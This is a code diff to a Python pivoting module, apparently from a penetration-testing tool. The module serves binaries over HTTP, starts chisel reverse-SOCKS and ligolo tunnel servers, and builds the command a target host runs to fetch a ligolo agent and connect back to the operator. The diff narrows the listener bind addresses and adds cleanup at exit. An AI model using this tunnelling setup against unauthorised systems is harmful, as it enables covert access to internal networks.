@@ -24,6 +24,7 @@ here decides authorization. The caller passes in-scope peers only.
 
 from __future__ import annotations
 
+import atexit
 import contextlib
 import os
 import shutil
@@ -92,8 +93,13 @@ class PivotHandle:
                 if process.poll() is None:
                     os.killpg(os.getpgid(process.pid), signal.SIGTERM)
         for process in reversed(self.processes):
-            with contextlib.suppress(Exception):
+            try:
                 process.wait(timeout=5)
+            except Exception:
+                with contextlib.suppress(Exception):
+                    os.killpg(os.getpgid(process.pid), signal.SIGKILL)
+                with contextlib.suppress(Exception):
+                    process.wait(timeout=2)
         self.processes.clear()
 
 
@@ -165,10 +171,19 @@ def _spawn(argv: list[str], log_path: Path) -> subprocess.Popen:
     return process
 
 
-def _start_file_server(directory: Path, port: int, log_path: Path) -> subprocess.Popen:
+def _start_file_server(directory: Path, port: int, log_path: Path, bind_host: str) -> subprocess.Popen:
     directory.mkdir(parents=True, exist_ok=True)
     return _spawn(
-        [shutil.which("python3") or "python3", "-m", "http.server", str(port), "--bind", "0.0.0.0", "--directory", str(directory)],
+        [
+            shutil.which("python3") or "python3",
+            "-m",
+            "http.server",
+            str(port),
+            "--bind",
+            bind_host,
+            "--directory",
+            str(directory),
+        ],
         log_path,
     )
 
@@ -205,6 +220,12 @@ def ligolo_command(operator_host: str, file_port: int, tunnel_port: int) -> str:
         "ligolo-agent.exe",
         f"-connect {operator_host}:{tunnel_port} -ignore-cert",
     )
+
+
+def _track(handle: PivotHandle) -> PivotHandle:
+    """Register crash-time cleanup for one started pivot."""
+    atexit.register(handle.cleanup)
+    return handle
 
 
 def start(
@@ -247,25 +268,36 @@ def start(
         raise PivotError("operator host is empty")
 
     file_log = LOG_DIR / f"fileserver_{file_port}.log"
-    processes = [_start_file_server(BIN_DIR, file_port, file_log)]
+    processes = [_start_file_server(BIN_DIR, file_port, file_log, host)]
     if tool == "chisel":
         port = _free_port(tunnel_port or DEFAULT_CHISEL_PORT)
         log_path = LOG_DIR / f"chisel_{port}.log"
         processes.append(
             _spawn(
-                [str(CHISEL_LINUX), "server", "--reverse", "--socks5", "--port", str(port)],
+                [
+                    str(CHISEL_LINUX),
+                    "server",
+                    "--reverse",
+                    "--socks5",
+                    "--host",
+                    host,
+                    "--port",
+                    str(port),
+                ],
                 log_path,
             )
         )
-        return PivotHandle(
-            tool="chisel",
-            operator_host=host,
-            command=chisel_command(host, file_port, port),
-            socks_host="127.0.0.1",
-            socks_port=socks_port,
-            processes=processes,
-            log_path=log_path,
-            file_server_port=file_port,
+        return _track(
+            PivotHandle(
+                tool="chisel",
+                operator_host=host,
+                command=chisel_command(host, file_port, port),
+                socks_host="127.0.0.1",
+                socks_port=socks_port,
+                processes=processes,
+                log_path=log_path,
+                file_server_port=file_port,
+            )
         )
     port = _free_port(tunnel_port or DEFAULT_LIGOLO_PORT)
     log_path = LOG_DIR / f"ligolo_{port}.log"
@@ -280,18 +312,20 @@ def start(
                 "-selfcert-cache",
                 str(PIVOT_DIR / "selfcerts"),
                 "-laddr",
-                f"0.0.0.0:{port}",
+                f"{host}:{port}",
             ],
             log_path,
         )
     )
-    return PivotHandle(
-        tool="ligolo",
-        operator_host=host,
-        command=ligolo_command(host, file_port, port),
-        processes=processes,
-        log_path=log_path,
-        file_server_port=file_port,
+    return _track(
+        PivotHandle(
+            tool="ligolo",
+            operator_host=host,
+            command=ligolo_command(host, file_port, port),
+            processes=processes,
+            log_path=log_path,
+            file_server_port=file_port,
+        )
     )
 
 
